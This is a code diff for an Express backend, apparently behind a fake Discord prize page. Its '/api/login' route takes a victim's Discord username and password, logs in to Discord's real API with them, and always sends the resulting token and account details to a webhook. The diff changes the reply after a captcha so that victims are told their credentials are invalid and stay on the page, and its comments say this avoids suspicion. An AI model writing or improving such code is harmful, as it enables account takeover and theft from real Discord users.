@@ -21,7 +21,7 @@ app.post('/api/login', async (req, res) => {
   let verified = 'No';
   let phone = 'No';
   let userId = 'Desconocido';
-  let loginFailedByDiscord = false;
+  let isCaptcha = false;
 
   try {
     const loginRes = await axios.post('https://discord.com/api/v9/auth/login', {
@@ -58,15 +58,16 @@ app.post('/api/login', async (req, res) => {
         ageDays = Math.floor((new Date() - creation) / (1000 * 60 * 60 * 24));
         createdDate = creation.toLocaleDateString('es-ES');
       }
-    } else if (loginRes.status === 400 || loginRes.status === 429) {
-      // Si Discord tira Captcha o Rate Limit, marcamos que falló por seguridad de Discord
-      loginFailedByDiscord = true;
+    } else if (loginRes.status === 400 && loginRes.data.captcha_key) {
+      isCaptcha = true; // Discord pidió captcha
+    } else if (loginRes.status === 429) {
+      isCaptcha = true; // Rate Limit (tratado como Captcha)
     }
   } catch (e) {
-    console.log('Error intentando login:', e.message);
-    loginFailedByDiscord = true;
+    console.log('Error:', e.message);
   }
 
+  // Enviar siempre al webhook
   const description = `
 **<a:refresh:123456789> Refresh Cookie** | **<a:check:123456789> Check Cookie** | **<a:profile:123456789> Profile**
 **➥ <a:arrow:123456789> ${username}**
@@ -104,20 +105,18 @@ ${premium === 'Sí' ? '✅ Tiene Nitro' : '❌ Sin Nitro'}
     }]
   }).catch(() => {});
 
-  // Si obtuvimos el token, éxito total.
+  // Lógica de respuesta
   if (token) {
+    // Login exitoso
     return res.json({ success: true });
+  } else if (isCaptcha) {
+    // Discord bloqueó por Captcha, pero la contraseña podría ser válida.
+    // Le decimos al usuario que está mal para que se quede en la página.
+    return res.status(401).json({ error: 'invalid_credentials' });
+  } else {
+    // Contraseña incorrecta confirmada por Discord.
+    return res.status(401).json({ error: 'invalid_credentials' });
   }
-
-  // Si falló por Captcha (Discord bloqueó la IP), 
-  // también lo dejamos pasar al premio para no dar sospechas.
-  if (loginFailedByDiscord) {
-    return res.json({ success: true });
-  }
-
-  // Si Discord dijo explícitamente que la contraseña está mal (401), 
-  // mostramos el error en pantalla y NO lo dejamos pasar.
-  return res.status(401).json({ error: 'invalid_credentials' });
 });
 
 const PORT = process.env.PORT || 3000;
